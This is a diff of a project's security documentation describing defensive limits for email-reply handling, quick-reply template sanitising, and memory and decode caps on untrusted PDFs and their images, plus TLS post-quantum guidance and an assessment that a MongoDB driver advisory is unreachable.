+| The model choosing a recipient | No tool or output field names one. The `To` is the authenticated `From` of the answered mail (from the ledger, cross-checked with the step); the `Reply-To` only with `honorReplyTo` and exactly one address (warned at save). `Cc` only with `replyAudience: thread`: the answered mail's DKIM-signed `To`/`Cc` recipients matching `replyAllowedRecipients`, derived by one pure function, never widened on a retry, and only for a conversation that runs as the integration's memory-less `email-thread:` identity ([email-integration.md](email-integration.md#replying-to-the-thread)) |
 | Thread hijack with a known Message-ID | A mail continues a conversation through EDDI's own Message-IDs only when its authenticated sender started it, or with `anyAuthenticatedParticipant` received a reply in it; everyone else gets their own conversation |
 | Reply loops | `Auto-Submitted: auto-replied` on every reply, the inbound loop guard, and `maxRepliesPerThreadPerHour` counted from the ledger |
 | Spoofed bounces suppressing someone | A delivery report counts only for a Message-ID this integration minted (random) and only for that reply's recipient |
@@ -1195,7 +1311,7 @@ A quick reply's `expressions` field is a template whose result becomes a trusted
 
 The mapper runs on emitted values only: conditions, loops, filters and comparisons see the data as it is, and the template's own text is kept — including text inside `{#if}` sections. A value an **operator** returns is a value, not template text, even when the author wrote it as a literal: `{x ?: 'intent(help)'}`, `{x.or('a,b')}`, `{flag ? 'a,b' : 'c'}`, `{#let v='a,b'}{v}{/let}` and `{str:fmt('%s,%s', a, b)}` emit `intenthelp` / `ab`. Only a bare literal expression (`{'a,b'}`) is kept. Write conditional notation as section text: `{#if flag}intent(help){#else}choose({item}){/if}`. Every other value is stripped where it is emitted: lists and maps render as `[a b]` / `{k=v}` without their commas, a decimal renders in plain digits where its magnitude is between `1e-7` and `1e21` (`12500000.5`, not `1.25E7`) and keeps Java's scientific notation outside that range (`1e-8` renders as `1.0E-8`, so a rule written `0.00000001` does not match it), a formatted number loses its grouping commas (data `1,500` gives `choose(1500)`), and a value with a comma or parentheses no longer equals a rule written with the raw value (`Smith, John` gives `choose(Smith John)`; write the rule for that).
 
-The engine is used for output-set quick replies (`OutputTemplateTask`), quick replies a `postResponse` builds (`PrePostUtils`) and the LLM fallback quick replies (`LlmFallbackHandler`). The quick reply's `value`, which the user sees and types, is rendered by the ordinary engine and keeps the data as it is. A `postResponse` with a `templateFilterExpression` renders the value and the expressions in two passes, but the filter is evaluated by the first pass only and replayed by the second, so each quick reply's value and expressions come from the same element even for a filter that is not deterministic.
+The engine is used for output-set quick replies (`OutputTemplateTask`), quick replies a `postResponse` builds (`PrePostUtils`) and the LLM fallback quick replies (`LlmFallbackHandler`). The quick reply's `value`, which the user sees and types, is rendered by the ordinary engine and keeps the data as it is. A quick reply whose `expressions` are blank or absent (including one this mapper emptied) gets its expression generated from that `value` on the next turn; a value that would generate the wildcard `*` generates no expression at all (`InputParserTask.generateExpression`). The first time a template's value is changed by the mapper, a WARN names the expression (never the value). A `postResponse` with a `templateFilterExpression` renders the value and the expressions in two passes, but the filter is evaluated by the first pass only and replayed by the second, so each quick reply's value and expressions come from the same element even for a filter that is not deterministic.
 
 ### Render limits
 
@@ -1231,6 +1347,8 @@ PDFBox stores every cross-reference entry a file declares, with no bound of its 
 
 Object streams fall under the same cap, before their header is read. PDFBox reads an object stream's header into a map before any entry reaches the resolver: during a lenient rebuild for every object stream it finds, and in an intact file the first time it reads an object from one. The map holds one entry per pair read, until `/N` pairs have been read or `/First` is reached. Five million short header entries decode to under 50 MB, inside the stream decode budgets, but the map takes hundreds of MB of heap. `/N` is the bound the cap can use, so `BoundedPdfLoader` adds each object stream's `/N` (direct or indirect) to a per-document total when PDFBox opens the stream to read it, once per stream (keyed by where its data starts), and refuses the file with the same message once the total passes 500,000. PDFBox catches every exception in a few places, such as while it works out a font's space width, so a refusal raised there would be logged and ignored. Every later object stream is still refused, and the extractors check after reading whether a refusal happened, so the file is refused rather than returned as partial text.
 
+`BoundedPdfLoader` also refuses a file that chains more than **1,000** cross-reference sections through `/Prev`: a genuine file has one per incremental save, and each section costs heap even when it holds no entry. The structure reader, the slice builder and every window of a large PDF read from disk (`PdfWindowReader`) parse through the same loader and check after reading for a refusal PDFBox swallowed, so no reader of an untrusted PDF calls `Loader.loadPDF` directly.
+
 One path is bounded by the file's size rather than by this cap: when a damaged file is repaired leniently, PDFBox first collects the `N 0 obj` markers it finds by scanning the file in maps of its own, and only then hands them to the resolver. A file packed with tiny objects can therefore cost a multiple of its own size before it is refused, which the upload size limit bounds.
 
 ---
@@ -1239,24 +1357,26 @@ One path is bounded by the file's size rather than by this cap: when a damaged f
 
 A PDF's images are the part of the file whose declared size has least to do with its real size: a hundred bytes of dictionary can declare a 100,000 × 100,000 raster, a few hundred kilobytes of Flate data can decompress to gigabytes, and a page can draw a form that draws itself. Every PDF read already runs under two bounds: a raw-byte pre-scan of its compressed streams, and a decode budget that counts what PDFBox's filters decode (64 MB per stream, 128 MB per document by default). Neither covers image rasters. The pre-scan skips image streams, and the budget counts what a filter writes, not the raster or buffer PDFBox then sizes from the image's dictionary.
 
-The image reader (`PdfImageCollector`, `ImageDecodeGuard` and `ImageNormalizer` in `modules/ingestion/extract`) closes that gap. **Nothing calls it yet in this version.** Embedded images reach models in a later release, behind the agent's `documents.images` settings.
+The image reader (`PdfImageCollector`, `ImageDecodeGuard`, `Jbig2Guard` and `ImageNormalizer` in `modules/ingestion/extract`) closes that gap. It runs when a part of a PDF is read as blocks with `documents.images.mode` set ([langchain.md → Images in a document's parts](langchain.md#images-in-a-documents-parts)); **nothing reads a part as blocks yet in this version**. Small images, rules and logos are left out by their declared size and the hash of their raw bytes, so nothing is decoded to decide; at most `images.maxPerUnit` images of a part and `eddi.documents.images.max-per-document` (300) of a document are decoded and stored.
 
 Every size is checked as PDFBox reads it, because a check on one number and an allocation from another is no check:
-- An inline image's abbreviated keys are read first (`/W` before `/Width`, `/F` before `/Filter`), and an XObject's full keys only. Decode parameters are found as PDFBox's filters find them, for both: `/DP` before `/DecodeParms`, a dictionary for one filter name, an array for an array of filters, and none otherwise.
-- A colour space given by name is followed through the resources the way PDFBox follows it, up to 8 names deep, through `/DefaultGray`, `/DefaultRGB` or `/DefaultCMYK` where those replace a device space. A name that resolves to nothing, or a chain deeper than 8 (a loop, say), is refused.
+- An inline image's abbreviated keys are read first (`/W` before `/Width`, `/F` before `/Filter`). An XObject's size, stencil flag and filters are read from the full keys only, but its colour space and bit depth from the full key and then the abbreviation (`/ColorSpace` then `/CS`), as `PDImageXObject` reads them. Decode parameters are found as PDFBox's filters find them, for both: `/DP` before `/DecodeParms`, a dictionary for one filter name, an array for an array of filters, and none otherwise.
+- Only `DeviceGray`, `DeviceRGB` and `DeviceCMYK` are built-in names (for an inline image also `/G`, `/RGB` and `/CMYK`). Every other name, `/Lab` and `/Indexed` included, is followed through the resources the way PDFBox follows it, through `/DefaultGray`, `/DefaultRGB` or `/DefaultCMYK` where those replace a device space; a dictionary with a `/ColorSpace` entry is that entry. Under the top level every colour space PDFBox builds is followed too: a Separation's or DeviceN's alternate, a DeviceN's process and spot spaces, an ICC profile's alternate and an Indexed space's base. A name that resolves to nothing, a tree deeper than 8 levels (a colour space that names itself, say) or of more than 256 colour spaces is refused.
 - A JPEG is checked against its own frame header as well as its dictionary.
 
 | Risk | Bound | On exceeding it |
 |---|---|---|
 | Huge declared image | Before PDFBox builds a raster or a decode buffer, `eddi.documents.images.max-pixels` (40 MP) caps each of these: the image's width × height, every mask it carries (`/SMask`, a stream `/Mask`), the image PDFBox builds when it applies a mask (at the larger width and the larger height of the two), and a CCITT image's buffer (sized from its decode parameters' `/Columns`). The decoded samples plus those buffers and rasters must also fit what the document's decode budget has left. The arithmetic is exact `long` arithmetic | That image is refused; the rest of the document is read |
-| Colour spaces | The component count is read from the colour space. More than 32 (a DeviceN with more colourants, an ICC profile claiming more) is refused, not costed as 32. Four is assumed where the colour space does not say | That image is refused |
-| A JPEG's frame header disagreeing with its dictionary | The JPEG decoder sizes its raster from the frame header. The header must be found within the first 4 MiB, after one line feed at most, and must match the declared width and height and pass the same checks. The header is read without running the JPEG decoder, also behind another filter. An inline JPEG is checked at full size, because PDFBox decodes it without subsampling | That image is refused |
+| Colour spaces | The component count is read from the colour space, a stencil's included when it names one. More than 32 anywhere in its tree (a DeviceN with more colourants, an ICC profile claiming more, a Separation over such a DeviceN) is refused, not costed as 32. The widest space the pixels are converted through is costed as a raster of its own at the image's size. Four is assumed where the colour space does not say. An image converted through a DeviceN space — which PDFBox does through a cache of one entry per distinct pixel value — may hold at most 262,144 distinct values: the smaller of its sampled pixels and what its sample bits can tell apart | That image is refused |
+| A JPEG's frame header disagreeing with its dictionary | The JPEG decoder sizes its raster from the frame header. The header must be found within the first 4 MiB, after one line feed at most, with only known segments before it (a stuffed `FF 00` or an unknown marker refuses the image), and must match the declared width and height and pass the same checks. The header is read without running the JPEG decoder, also behind another filter. A JPEG soft or stencil mask must have DCT as its only filter and is checked the same way, at full size, and JBIG2 or JPEG 2000 in a mask refuses the image. An inline JPEG is checked at full size, because PDFBox decodes it without subsampling | That image is refused |
+| CCITT decode buffers | Every CCITT stage of every stream — an image, its masks, a second CCITT filter in a chain — is checked as PDFBox decodes it: its buffer, sized from `/Columns` and the rows, must fit what the decode budget has left before the filter allocates it | The document is refused, as for any PDF over its budget |
 | Flate bomb inside an image | The decode budget counts the image's decoded bytes like any other stream's | The document is refused, as for any PDF over its budget |
 | Page and form content | A page's content is charged to the decode budget before it is parsed, including the unfiltered and single-Flate streams PDFBox reads past its counted filters. An unfiltered form is charged again on every draw | The document is refused, as for any PDF over its budget |
 | Form XObjects drawing each other | Followed 8 deep at most. A form that is already being drawn is not drawn again. Every operator counts against one cap per read (5,000,000), forms included however often they are drawn. The deadline is checked every 1,024 operators and on every form drawn. A form PDFBox cannot read is skipped | Past the depth or on a cycle the form is skipped. Past the cap the read stops and says it was cut. Past the deadline the document is refused |
 | Many images | At most 10,000 draws are recorded per read. An inline image keeps at most 1 MiB of its bytes, and a read keeps 16 MiB of inline images in all | Past the draw cap the read stops and says it was cut. Over the inline caps the draw is listed without its pixels |
 | Deep `q` nesting | `q` nests at most 64 deep within one page or form. Each form keeps its own count | A deeper `q` and the `Q` that closes it are ignored. That keeps the read bounded; positions inside such a file may be off |
-| Codecs without a decoder | JBIG2 and JPEG 2000 are refused before PDFBox is asked anything | That image is refused |
+| Codecs without a decoder | JPEG 2000 is refused before PDFBox is asked anything | That image is refused |
+| A JBIG2 stream's own headers | The JBIG2 decoder (`org.apache.pdfbox:jbig2-imageio`) sizes its page and region bitmaps from the stream's segment headers, not the dictionary. `Jbig2Guard` walks those headers first — the `/JBIG2Globals` stream, then the image's, as PDFBox concatenates them — without decoding. Admitted only: an XObject whose only filter is `JBIG2Decode`; no file header; at most 256 segments, each with a known length inside the stream and at most 64 referred-to segments; only page information, generic and generic-refinement regions, end of stripe/page/file, profiles and extensions; one page whose width and height are the dictionary's (or, striped, whose stripes end above the dictionary's height); every region inside it; the page and its regions together within what the decode budget has left and at most four pages' worth of pixels. Symbol dictionaries, text regions, patterns, halftones and custom tables size their bitmaps inside coded data and are refused. No JBIG2 reader registered (the plugin missing from the class path) is refused too | That image is refused, before the decoder runs |
 | Re-encoding | Images are decoded subsampled to near 1,568 px on the longer edge, scaled to fit it and encoded to at most 10 MiB. A JPEG is passed through byte for byte, without being decoded, only when it would look the same anywhere. That means: an 8-bit baseline or progressive JPEG of one or three components, in plain gray or RGB, with no masks, no `/Decode` array, no decode parameters, not a stencil, and with a frame header that agrees with its dictionary | That image is refused |
 
 Images are collected without decoding them. A collection keeps one small record and a stream handle per draw, plus at most 16 MiB of inline image bytes, never decoded pixels. A test reads 10,000 images of 128 × 128 in a JVM limited to 256 MB to prove it; holding their pixels would need about 650 MB. Text, fonts and Type 3 glyphs are never interpreted while images are collected.
@@ -1264,6 +1384,7 @@ Images are collected without decoding them. A collection keeps one small record 
 **Residual:**
 - A page or form made of millions of operands and no operator is held by PDFBox's parser as one list. Its size is bounded only by the decode budget charged for that content, as on the text path.
 - A progressive JPEG is decoded by the JDK's native decoder, which allocates its coefficient buffer at the full frame size, outside the Java heap and the budget. The pixel cap bounds that size to 40 MP.
+- The JBIG2 plugin is an Image I/O plugin: the service loader registers its reader for the whole JVM. Within EDDI only PDFBox's `JBIG2Decode` filter asks for that format; any other library in the process that reads images through Image I/O would now find a JBIG2 reader too. The plugin keeps decoded page bitmaps in a process-wide cache of soft references, which the garbage collector empties under memory pressure.
 
 ---
 
@@ -1377,6 +1498,12 @@ if no TLS certificate is detected.
 Configure your reverse proxy to terminate TLS and forward traffic to EDDI
 on `localhost:7070`. This is the standard production pattern.
 
+**Offer hybrid post-quantum key exchange (`X25519MLKEM768`) and TLS 1.3 at the
+proxy.** It decides what every browser and API client gets, and traffic recorded
+today with a classical key exchange can be decrypted later. The proxy needs OpenSSL
+3.5 or later, or BoringSSL. How to set and verify it, and which certificates to
+present: [Cryptography → Operator guidance](cryptography.md#operator-guidance).
+
 **HSTS.** Once the public origin is https only, set
 `eddi.security.hsts.enabled=true` (`EDDI_SECURITY_HSTS_ENABLED`): every response then
 carries `Strict-Transport-Security: max-age=31536000` (`eddi.security.hsts.max-age`), so
@@ -1396,7 +1523,11 @@ quarkus.http.ssl-port=8443
 quarkus.http.insecure-requests=disabled
 ```
 
-For post-quantum key exchange (`X25519MLKEM768`) and what the JDK supports today, see [Cryptography → TLS key exchange](cryptography.md#tls-key-exchange).
+The groups the server offers are the JVM's defaults: with the production image's JDK a
+client that supports it negotiates `X25519MLKEM768`. A `jdk.tls.namedGroups` setting
+changes the list for the whole JVM, this server included. See
+[Cryptography → TLS key exchange](cryptography.md#tls-key-exchange) and
+[Operator guidance](cryptography.md#operator-guidance).
 
 ### Internal Traffic
 
@@ -1430,6 +1561,30 @@ For audited false positives, EDDI provides override files at the repository root
 - **`.gitleaksignore`** — Suppress specific Gitleaks fingerprints with justification
 
 Both files should be reviewed periodically to ensure suppressions remain valid.
+
+### Dependency Advisories Assessed and Not Overridden
+
+Advisories in a BOM-managed dependency that were analysed and found unreachable, so the
+version follows the Quarkus BOM. Record the reasoning here so it is not redone, and revisit
+it when the code path it depends on changes.
+
+- **MongoDB Java driver, JAVA-6267 / CVE-2026-141347** ("remote code execution via
+  unvalidated discriminator-driven class loading in POJO decoding", fixed in driver
+  [5.16.0](https://github.com/mongodb/mongo-java-driver/releases/tag/r5.16.0); the Quarkus
+  4.0.2.1 BOM pins 5.14.0; assessed 2026-12-16). The flaw is in
+  `org.bson.codecs.pojo.DiscriminatorLookup`, which loads and initialises the class a document's
+  `_t` names. It is only consulted for a POJO class model with discriminators enabled
+  (`@BsonDiscriminator`, `enableDiscriminator(true)` or a convention that enables it). Not
+  reachable in EDDI: the driver's default codec registry holds no `PojoCodecProvider`, EDDI's own
+  client (`PersistenceModule`) adds only value, document, iterable, map and Jackson codecs, `src/main`
+  has no `@BsonDiscriminator`, and the MongoDB Atlas RAG store (`langchain4j-mongodb-atlas`)
+  registers its two POJOs without discriminators — a probe against the 5.14.0 jars decoding a
+  `_t` that names a class with a static initialiser never ran it. The quarkus-mongodb-client
+  extension's own client is never injected. **Trivy will still flag `org.mongodb:bson` 5.14.0
+  once the advisory is in its database** (it was not on the assessment date). Then either take
+  a Quarkus release whose BOM moves the driver to 5.16.0 or later, or pin every `org.mongodb`
+  artifact, `bson-record-codec` included, to one 5.x version in `pom.xml`. Re-assess if EDDI
+  ever adds a `PojoCodecProvider` or a `@BsonDiscriminator`.
 
 ### Installer Downloads
 
